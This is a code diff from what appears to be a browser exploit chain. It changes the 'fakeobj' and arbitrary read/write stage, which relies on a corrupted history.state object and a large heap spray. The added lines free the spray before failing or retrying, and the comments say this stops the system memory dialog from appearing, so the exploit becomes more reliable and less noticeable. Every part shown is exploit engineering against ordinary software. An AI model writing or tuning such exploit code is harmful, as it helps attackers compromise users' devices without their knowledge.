@@ -180,6 +180,11 @@ const arw = {
         const corrupted = history.state;
 
         if (corrupted.length !== 0x50001) {
+          // Release the crafted/spray arrays before failing: history.state
+          // still references them, and holding them while the caller retries
+          // doubles the peak heap and triggers the system memory dialog.
+          history.replaceState(null, '');
+          if (globalThis.freeWobkotSpray) globalThis.freeWobkotSpray();
           throw new Error('fakeobj failed !!');
         }
 
@@ -219,6 +224,10 @@ const arw = {
         const retry_len = (typeof globalThis.WOBKOT_SPRAY_LEN === 'number' && globalThis.WOBKOT_SPRAY_LEN < 0x200000)
           ? 0x200000 : 0x400000;
         logger.warn(`fakeobj failed (${err.message}); retrying once with ${retry_len >> 20} MiB spray`);
+        // Free the failed attempt first so the retry does not allocate on top
+        // of the retained spray (that peak is what pops the memory dialog).
+        try { history.replaceState(null, ''); } catch (e) {}
+        if (globalThis.freeWobkotSpray) globalThis.freeWobkotSpray();
         globalThis.WOBKOT_SPRAY_LEN = retry_len;
         fake = fakeobj(fake_addr);
       }
